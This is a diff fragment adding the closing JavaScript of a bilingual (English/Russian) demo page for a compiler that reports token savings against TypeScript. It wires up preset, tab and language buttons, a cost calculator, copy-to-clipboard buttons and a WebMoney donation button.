+    function runCompile() {
+      const src = editor.value;
+      lastResult = compile(src);
+
+      elTokenBadge.textContent = `${lastResult.metrics.elangueTokens} tokens`;
+      tsTokenBadge.textContent = lastResult.ok
+        ? `${lastResult.metrics.typescriptTokens} TS tokens (-${lastResult.metrics.tokenReductionPct}%)`
+        : 'blocked by security checker';
+
+      if (lastResult.ok) {
+        statusPill.className = 'status-pill status-ok';
+        statusPill.textContent = lang === 'ru' ? '✔ Безопасно скомпилировано' : '✔ Compiled safely';
+      } else {
+        statusPill.className = 'status-pill status-err';
+        statusPill.textContent =
+          lang === 'ru'
+            ? `✖ Заблокировано (${lastResult.diagnostics.length} ошибок)`
+            : `✖ Blocked (${lastResult.diagnostics.length} errors)`;
+      }
+
+      renderOutput();
+      updateCalculator();
+    }
+
+    function updateDonateBtnText() {
+      const amt = Math.max(1, Number(donateAmount.value) || 25);
+      donateActionBtn.textContent = lang === 'ru' ? `Поддержать $${amt} (WebMoney)` : `Support $${amt} via WebMoney`;
+    }
+
+    document.querySelectorAll('.lang-btn').forEach((btn) => {
+      btn.addEventListener('click', () => {
+        applyLang(btn.dataset.lang);
+        runCompile();
+      });
+    });
+
+    document.querySelectorAll('.preset-btn').forEach((btn) => {
+      btn.addEventListener('click', () => {
+        document.querySelectorAll('.preset-btn').forEach((b) => b.classList.remove('active'));
+        btn.classList.add('active');
+        editor.value = PRESETS[btn.dataset.preset];
+        runCompile();
+      });
+    });
+
+    document.querySelectorAll('.tab').forEach((tab) => {
+      tab.addEventListener('click', () => {
+        document.querySelectorAll('.tab').forEach((t) => t.classList.remove('active'));
+        tab.classList.add('active');
+        currentTab = tab.dataset.tab;
+        renderOutput();
+      });
+    });
+
+    document.querySelectorAll('.tier-btn').forEach((btn) => {
+      btn.addEventListener('click', () => {
+        document.querySelectorAll('.tier-btn').forEach((b) => b.classList.remove('active'));
+        btn.classList.add('active');
+        donateAmount.value = btn.dataset.amt;
+        updateDonateBtnText();
+      });
+    });
+
+    donateAmount.addEventListener('input', updateDonateBtnText);
+
+    document.getElementById('copyPromptBtn').addEventListener('click', async () => {
+      const promptText = document.getElementById('agentPromptBox').textContent;
+      try { await navigator.clipboard.writeText(promptText); } catch {}
+      const btn = document.getElementById('copyPromptBtn');
+      btn.textContent = lang === 'ru' ? 'Скопировано!' : 'Copied!';
+      setTimeout(() => { btn.textContent = I18N[lang].step2_copy; }, 1600);
+    });
+
+    document.getElementById('copyWalletBtn').addEventListener('click', async () => {
+      const addr = document.getElementById('walletAddr').textContent;
+      try { await navigator.clipboard.writeText(addr); } catch {}
+      const btn = document.getElementById('copyWalletBtn');
+      btn.textContent = lang === 'ru' ? 'Скопировано!' : 'Copied!';
+      setTimeout(() => { btn.textContent = I18N[lang].don_copy; }, 1600);
+    });
+
+    editor.addEventListener('input', runCompile);
+    benchSelect.addEventListener('change', updateCalculator);
+    tasksSlider.addEventListener('input', updateCalculator);
+    priceSlider.addEventListener('input', updateCalculator);
+    downscaleToggle.addEventListener('change', updateCalculator);
+
+    editor.value = PRESETS.safe_api;
+    applyLang('en');
+    runCompile();
+  </script>
+</body>
+</html>
